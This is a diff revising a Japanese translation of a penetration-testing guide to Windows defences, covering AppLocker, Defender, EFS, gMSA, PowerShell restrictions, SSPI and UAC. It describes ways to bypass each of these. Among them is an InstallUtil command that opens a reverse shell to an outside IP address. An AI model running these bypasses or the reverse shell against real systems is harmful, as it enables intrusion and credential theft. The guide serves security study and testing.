@@ -4,14 +4,14 @@
 
 ## <span class="translation-source-anchor" id="applocker-policy"></span>AppLocker ポリシー
 
-アプリケーションの許可リストとは、システム上に存在し、実行を許可される承認済みソフトウェアアプリケーションまたは実行可能ファイルの一覧です。組織固有のビジネスニーズに合わない有害なマルウェアや未承認ソフトウェアから環境を保護することを目的としています。
+アプリケーションのホワイトリストとは、システム上に存在し、実行することを許可された承認済みソフトウェアアプリケーションまたは実行可能ファイルの一覧です。その目的は、組織固有のビジネスニーズに沿わない有害なマルウェアや未承認ソフトウェアから環境を保護することです。
 
-[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker)は Microsoft の**アプリケーション許可リストソリューション**であり、システム 管理者が**ユーザーが実行できるアプリケーションやファイル**を制御できます。実行可能ファイル、スクリプト、Windows インストーラーファイル、DLL、パッケージアプリ、パッケージアプリのインストーラーを**きめ細かく制御**できます。\
-組織では、**cmd.exe と PowerShell.exe をブロック**し、特定のディレクトリへの書き込みアクセスを制限することがよくありますが、**これらはすべて回避可能**です。
+[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) は、Microsoft の **アプリケーションのホワイトリスト化ソリューション**であり、システム 管理者が、ユーザーに実行を許可する**アプリケーションとファイルを制御**できます。実行可能ファイル、スクリプト、Windows インストーラーファイル、DLL、パッケージ化されたアプリ、パッケージ化されたアプリのインストーラーを**きめ細かく制御**できます。\
+組織では、**cmd.exe と PowerShell.exe をブロック**し、特定のディレクトリへの書き込みアクセスを制限することがよくありますが、**これらはすべて回避できます**。
 
 ### <span class="translation-source-anchor" id="check"></span>確認
 
-ブラックリスト／ホワイトリストに登録されているファイル／拡張子を確認する：
+ブラックリスト／ホワイトリストに登録されているファイル／拡張子を確認します：
 
 ```bash
 Get-ApplockerPolicy -Effective -xml
@@ -22,13 +22,13 @@ $a = Get-ApplockerPolicy -effective
 $a.rulecollections
 ```
 
-このレジストリパスには AppLocker によって適用される構成とポリシーが含まれており、システムで現在適用されているルール一式を確認できます。
+このレジストリパスには、AppLocker によって適用される構成とポリシーが格納されており、システム上で現在適用されているルール一式を確認できます：
 
 - `HKLM\Software\Policies\Microsoft\Windows\SrpV2`
 
 ### <span class="translation-source-anchor" id="bypass"></span>バイパス
 
-- AppLocker ポリシーを回避するために使える**書き込み可能なフォルダー**：AppLocker が`C:\Windows\System32`または`C:\Windows`内のあらゆるものの実行を許可している場合、**書き込み可能なフォルダー**を利用して**これを回避**できます。
+- AppLocker ポリシーを回避するのに役立つ**書き込み可能なフォルダー**：AppLocker が`C:\Windows\System32`または`C:\Windows`内のあらゆるものの実行を許可している場合、**書き込み可能なフォルダー**を利用して**これを回避**できます。
 
 ```
 C:\Windows\System32\Microsoft\Crypto\RSA\MachineKeys
@@ -37,47 +37,47 @@ C:\Windows\Tasks
 C:\windows\tracing
 ```
 
-- 一般に**信頼されている** [**「LOLBAS」の**](https://lolbas-project.github.io/)バイナリも、AppLocker の回避に役立つ場合があります。
-- **不適切に記述されたルールも回避される可能性があります**
-  - たとえば、**`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`**、任意の場所に`allowed`という名前の**フォルダー**を作成すれば、実行が許可されます。
-  - 組織では、**`%System32%\WindowsPowerShell\v1.0\powershell.exe`実行ファイルのブロック**に重点を置くこともよくありますが、**その他**の[**PowerShell 実行ファイルの場所**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations)、たとえば`%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe`や`PowerShell_ISE.exe`を見落としがちです。
-- システムへの負荷が増えることや、問題が起きないことを確認するために多くのテストが必要になることから、**DLL の強制適用が有効になっていることはほとんどありません**。そのため、**DLL をバックドアとして使えば AppLocker を回避できます**。
-- [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick)または[**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick)を使うと、任意のプロセスで**PowerShell**コードを実行し、AppLocker を回避できます。詳細はこちら：[https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)。<sup>[[4]](#references)</sup>
+- 一般に**信頼されている** [**「LOLBAS」**](https://lolbas-project.github.io/)のバイナリも、AppLocker の回避に役立つ場合があります。
+- **不適切に記述されたルールも回避される可能性があります**。
+  - たとえば、**`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`**、任意の場所に **`allowed`という名前のフォルダー**を作成すれば、許可されます。
+  - 組織は、**`%System32%\WindowsPowerShell\v1.0\powershell.exe`実行可能ファイルのブロック**に重点を置きがちですが、**その他**の[**PowerShell 実行可能ファイルの場所**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations)、たとえば`%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe`や`PowerShell_ISE.exe`を見落としています。
+- システムへの負荷が増大し、何も壊れないことを確かめるために多くのテストが必要となるため、**DLL の適用が有効になっていることはほとんどありません**。そのため、**DLL をバックドアとして使えば AppLocker の回避に役立ちます**。
+- [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick)または[**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick)を使用すると、任意のプロセスで**Powershell**コードを実行し、AppLockerを回避できます。詳しくは、こちらを確認してください：[https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)。<sup>[[4]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="credentials-storage"></span>認証情報の保存場所
 
-### <span class="translation-source-anchor" id="security-accounts-manager-sam"></span>Security Accounts Manager（SAM）
+### <span class="translation-source-anchor" id="security-accounts-manager-sam"></span>セキュリティ アカウント マネージャー（SAM）
 
-このファイルにはローカルの認証情報が保存されており、パスワードはハッシュ化されています。
+ローカルの認証情報はこのファイルに保存されており、パスワードはハッシュ化されています。
 
-### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>Local Security Authority（LSA）- LSASS
+### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>ローカル セキュリティ機関（LSA）- LSASS
 
-**資格情報**（ハッシュ化済み）は、シングルサインオンのため、このサブシステムの**メモリ**に**保存**されます。\
-**LSA**は、ローカルの**セキュリティポリシー**（パスワードポリシー、ユーザー権限など）、**認証**、**アクセストークン**などを管理します。\
-LSAは、ローカルログインの場合は**SAM**ファイル内で入力された資格情報を**確認**し、ドメインユーザーを認証するために**ドメインコントローラー**と**通信**します。
+シングルサインオンのため、このサブシステムの**メモリ**に**認証情報**（ハッシュ化済み）が**保存**されています。\
+**LSA**はローカルの**セキュリティ ポリシー**（パスワード ポリシー、ユーザーのアクセス許可など）、**認証**、**アクセストークン**などを管理します。\
+ローカル ログインの場合、LSAは**SAM**ファイル内に提供された認証情報があるか**確認**し、ドメイン ユーザーを認証するために**ドメイン コントローラー**と**通信**します。
 
-**資格情報**は**LSASSプロセス**内に**保存**されます。Kerberosチケット、NTおよびLMのハッシュ、容易に復号できるパスワードなどです。
+Kerberosチケット、NTおよびLMハッシュ、簡単に復号できるパスワードなどの**認証情報**は、**LSASSプロセス**内に**保存**されています。
 
 ### <span class="translation-source-anchor" id="lsa-secrets"></span>LSAシークレット
 
-LSAは、次のような資格情報をディスクに保存することがあります。
+LSAは一部の認証情報をディスクに保存する場合があります。
 
-- Active Directoryのコンピューターアカウントのパスワード（ドメインコントローラーに接続できない場合）。
-- Windowsサービスアカウントのパスワード
+- Active Directoryのコンピューター アカウントのパスワード（ドメイン コントローラーに到達できない場合）。
+- Windowsサービス アカウントのパスワード
 - スケジュールされたタスクのパスワード
 - その他（IISアプリケーションのパスワードなど）
 
 ### NTDS.dit
 
-これはActive Directoryのデータベースです。ドメインコントローラーにのみ存在します。
+これはActive Directoryのデータベースです。ドメイン コントローラーにのみ存在します。
 
 ## Defender
 
-[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender)は、Windows 10およびWindows 11、ならびに一部のWindows Serverバージョンで利用できるウイルス対策ソフトウェアです。**`WinPEAS`** などの一般的なペンテストツールを**ブロック**します。ただし、こうした保護を**回避する方法**はあります。
+[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender)は、Windows 10およびWindows 11、ならびに一部のWindows Serverバージョンで利用できるウイルス対策ソフトウェアです。**`WinPEAS`** などの一般的なペンテストツールを**ブロック**します。ただし、これらの**保護を回避する**方法があります。
 
 ### <span class="translation-source-anchor" id="check-1"></span>確認
 
-**Defender**の**状態**を確認するには、PSコマンドレット **`Get-MpComputerStatus`** を実行します（有効かどうかを確認するには、**`RealTimeProtectionEnabled`** の値を確認します）。
+**Defender**の**状態**を確認するには、PSコマンドレット **`Get-MpComputerStatus`** を実行します（有効かどうかは **`RealTimeProtectionEnabled`** の値で確認できます）。
 
 <pre class="language-powershell"><code class="lang-powershell">PS C:\> Get-MpComputerStatus
 
@@ -96,7 +96,7 @@ NISEngineVersion                : 0.0.0.0
 PSComputerName                  :
 </code></pre>
 
-列挙するには、次のコマンドを実行することもできます。
+列挙するには、次のコマンドも実行できます。
 
 ```bash
 WMIC /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List
@@ -111,17 +111,17 @@ sc query windefend
 
 EFSは、**対称鍵**（**ファイル暗号化キー（FEK）**）を使用してファイルを暗号化し、保護します。この鍵はユーザーの**公開鍵**で暗号化され、暗号化されたファイルの$EFS**代替データストリーム**内に保存されます。復号が必要な場合、ユーザーのデジタル証明書に対応する**秘密鍵**を使用して、$EFSストリームからFEKを復号します。詳しい情報は[こちら](https://en.wikipedia.org/wiki/Encrypting_File_System)をご覧ください。
 
-**ユーザーの操作を介さない復号のシナリオ**には、次のものがあります。
+ユーザーの操作なしで行われる**復号のシナリオ**には、次のものがあります。
 
 - ファイルやフォルダーを[FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table)などのEFS非対応ファイルシステムに移動すると、自動的に復号されます。
-- SMB/CIFSプロトコル経由でネットワーク上に送信される暗号化ファイルは、送信前に復号されます。
+- SMB/CIFSプロトコルを介してネットワーク経由で送信される暗号化ファイルは、送信前に復号されます。
 
-この暗号化方式では、所有者は暗号化ファイルに**透過的にアクセス**できます。ただし、所有者のパスワードを変更してログインするだけでは、復号できません。
+この暗号化方式では、所有者は暗号化ファイルに**透過的にアクセス**できます。ただし、所有者のパスワードを変更してログインするだけでは復号できません。
 
-**要点**：
+**重要なポイント**：
 
-- EFSでは対称鍵FEKが使用され、ユーザーの公開鍵で暗号化されます。
-- 復号にはユーザーの秘密鍵を使用してFEKにアクセスします。
+- EFSは、ユーザーの公開鍵で暗号化された対称鍵FEKを使用します。
+- 復号では、ユーザーの秘密鍵を使ってFEKにアクセスします。
 - FAT32へのコピーやネットワーク経由の送信など、特定の条件下では自動的に復号されます。
 - 暗号化ファイルには、所有者が追加の操作なしでアクセスできます。
 
@@ -134,7 +134,7 @@ cipher /c \<file>を使って、ファイルに**アクセス**できる**ユー
 
 ### <span class="translation-source-anchor" id="decrypting-efs-files"></span>EFSファイルの復号
 
-#### <span class="translation-source-anchor" id="being-authority-system"></span>SYSTEM権限になる
+#### <span class="translation-source-anchor" id="being-authority-system"></span>Authority Systemになる
 
 この方法では、ホスト内で**被害ユーザー**の**プロセス**が**実行中**である必要があります。その場合、`meterpreter`セッションを使って、ユーザーのプロセスのトークンを偽装できます（`incognito`の`impersonate_token`）。または、ユーザーのプロセスに`migrate`するだけでもかまいません。
 
@@ -144,19 +144,19 @@ Mimikatzのドキュメントでは、ユーザーの証明書／秘密鍵のデ
 
 ## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>グループ管理サービスアカウント（gMSA）
 
-Microsoftは、ITインフラストラクチャにおけるサービスアカウントの管理を簡素化するため、**グループ管理サービスアカウント（gMSA）** を開発しました。「**パスワードを無期限にする**」設定が有効になっていることが多い従来のサービスアカウントとは異なり、gMSAはより安全で管理しやすいソリューションです。
+Microsoftは、ITインフラストラクチャにおけるサービスアカウントの管理を簡素化するため、**グループ管理サービスアカウント（gMSA）** を開発しました。「**パスワードを無期限にする**」設定が有効になっていることの多い従来のサービスアカウントとは異なり、gMSAはより安全で管理しやすいソリューションを提供します。
 
 - **パスワードの自動管理**：gMSAでは、複雑な240文字のパスワードが使用され、ドメインまたはコンピューターのポリシーに従って自動的に変更されます。この処理はMicrosoftのキー配布サービス（KDC）が行うため、手動でパスワードを更新する必要はありません。
 - **セキュリティの強化**：これらのアカウントはロックアウトされず、対話型ログインにも使用できないため、セキュリティが強化されます。
 - **複数ホストのサポート**：gMSAは複数のホスト間で共有できるため、複数のサーバーで実行されるサービスに最適です。
-- **スケジュールされたタスクの実行機能**：管理サービスアカウントとは異なり、gMSAはスケジュールされたタスクの実行をサポートします。
-- **SPN管理の簡素化**：コンピューターのsAMaccount情報またはDNS名に変更があると、システムがサービスプリンシパル名（SPN）を自動的に更新するため、SPNの管理が簡素化されます。
+- **スケジュールされたタスクの実行**：管理サービスアカウントとは異なり、gMSAはスケジュールされたタスクの実行をサポートします。
+- **SPN管理の簡素化**：コンピューターのsAMaccount情報またはDNS名が変更されると、システムがサービスプリンシパル名（SPN）を自動的に更新するため、SPN管理が簡素化されます。
 
 gMSAのパスワードはLDAPプロパティ _**msDS-ManagedPassword**_ に保存され、ドメインコントローラー（DC）によって30日ごとに自動的にリセットされます。このパスワードは、[MSDS-MANAGEDPASSWORD_BLOB](https://docs.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e)として知られる暗号化データブロブで、承認された管理者と、gMSAがインストールされているサーバーのみが取得できます。これにより安全な環境が確保されます。この情報にアクセスするには、LDAPSなどのセキュアな接続を使用するか、「Sealing & Secure」で接続を認証する必要があります。
 
 ![gMSAパスワードを取得するためのNTLM認証のリレー](../../images/asd1.png)<sup>[[1]](#references)</sup>
 
-このパスワードは[**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader)で読み取れます **：**<sup>[[2]](#references)</sup>
+このパスワードは[**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader)で読み取れます:<sup>[[2]](#references)</sup>
 
 ```
 /GMSAPasswordReader --AccountName jkohler
@@ -218,9 +218,9 @@ Notes:
 ../active-directory-methodology/laps.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>PS 制約付き言語モード
+## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>PowerShell の制約付き言語モード
 
-PowerShell の[**制約付き言語モード**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/)では、PowerShell を効果的に使用するために必要な機能の多くが**制限されます**。たとえば、COM オブジェクトがブロックされ、承認済みの .NET 型のみが許可されるほか、XAML ベースのワークフローや PowerShell クラスなども制限されます。
+PowerShell の[**制約付き言語モード**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/)は、COM オブジェクトのブロック、承認済みの .NET 型のみの許可、XAML ベースのワークフローや PowerShell クラスなど、PowerShell を効果的に使用するために必要な多くの機能を**制限します**。
 
 ### <span class="translation-source-anchor" id="check-2"></span>**確認**
 
@@ -237,7 +237,7 @@ Powershell -version 2
 ```
 
 現在の Windows バージョンでは、この回避策は機能しませんが、[**PSByPassCLM**](https://github.com/padovah4ck/PSByPassCLM) を使用できます。\
-**コンパイルするには、** **次の手順が必要な場合があります：** _**参照の追加**_ -> _参照_ ->_参照_ -> `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` さらに、**プロジェクトを .Net4.5 に変更します**。
+**コンパイルするには、** **場合によっては** _**参照の追加**_ -> _参照_ ->_参照_ を選び、次を追加する必要があります。`C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll`さらに、**プロジェクトを .Net4.5 に変更してください**。
 
 #### <span class="translation-source-anchor" id="direct-bypass"></span>直接的な回避方法：
 
@@ -251,9 +251,9 @@ C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogTo
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /revshell=true /rhost=10.10.13.206 /rport=443 /U c:\temp\psby.exe
 ```
 
-[**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) または [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) を使うと、任意のプロセス内で PowerShell コードを**実行**し、制約付きモードを回避できます。詳しくは、こちらを確認してください：[https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)。<sup>[[4]](#references)</sup>
+[**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick)または[**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick)を使用すると、任意のプロセス内で**PowerShell**コードを実行し、制約付きモードを回避できます。詳しくは、こちらを確認してください：[https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)。<sup>[[4]](#references)</sup>
 
-## <span class="translation-source-anchor" id="ps-execution-policy"></span>PS 実行ポリシー
+## <span class="translation-source-anchor" id="ps-execution-policy"></span>PowerShell の実行ポリシー
 
 既定では **Restricted（制限）** に設定されています。このポリシーを回避する主な方法：
 
@@ -285,26 +285,26 @@ $command = "Write-Host 'My voice is my passport, verify me.'" $bytes = [System.T
 
 SSPI は、通信する 2 台のマシンに適切な認証プロトコルを選択し、利用可能な場合は Kerberos を優先します。これらのプロトコルは、Windows に DLL としてインストールされるセキュリティ サポート プロバイダー（SSP）によって実装されます。ネゴシエートされたプロバイダーは、両方のピアでサポートされている必要があります。
 
-### <span class="translation-source-anchor" id="main-ssps"></span>主な SSP
+### <span class="translation-source-anchor" id="main-ssps"></span>主なSSP
 
-- **Kerberos**：優先されるプロトコル
+- **Kerberos**：推奨方式
   - %windir%\Windows\System32\kerberos.dll
-- **NTLMv1** と **NTLMv2**：互換性のため
+- **NTLMv1**と**NTLMv2**：互換性上の理由
   - %windir%\Windows\System32\msv1_0.dll
-- **Digest**：Web サーバーと LDAP で使用。パスワードは MD5 ハッシュ形式
+- **Digest**：WebサーバーとLDAPで使用。パスワードはMD5ハッシュ形式
   - %windir%\Windows\System32\Wdigest.dll
-- **Schannel**：SSL と TLS
+- **Schannel**：SSLとTLS
   - %windir%\Windows\System32\Schannel.dll
-- **Negotiate**：使用するプロトコル（Kerberos または NTLM）のネゴシエーションに使われます。既定では Kerberos が選択されます。
+- **Negotiate**：使用するプロトコル（KerberosまたはNTLM）をネゴシエートします。デフォルトはKerberosです。
   - %windir%\Windows\System32\lsasrv.dll
 
-#### <span class="translation-source-anchor" id="the-negotiation-could-offer-several-methods-or-only-one"></span>ネゴシエーションでは、複数の方法が提示される場合も、1 つだけ提示される場合もあります。
+#### <span class="translation-source-anchor" id="the-negotiation-could-offer-several-methods-or-only-one"></span>ネゴシエーションでは、複数の方式が提示される場合も、1つだけ提示される場合もあります。
 
 <a id="uac"></a>
 
-## <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC - ユーザー アカウント制御
+## <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC - ユーザーアカウント制御
 
-[ユーザー アカウント制御（UAC）](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works)は、**昇格された操作に対する同意プロンプト**を表示する機能です。
+[ユーザーアカウント制御（UAC）](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works)は、**昇格された操作に対する同意を求めるプロンプト**を表示する機能です。
 
 
 {{#ref}}
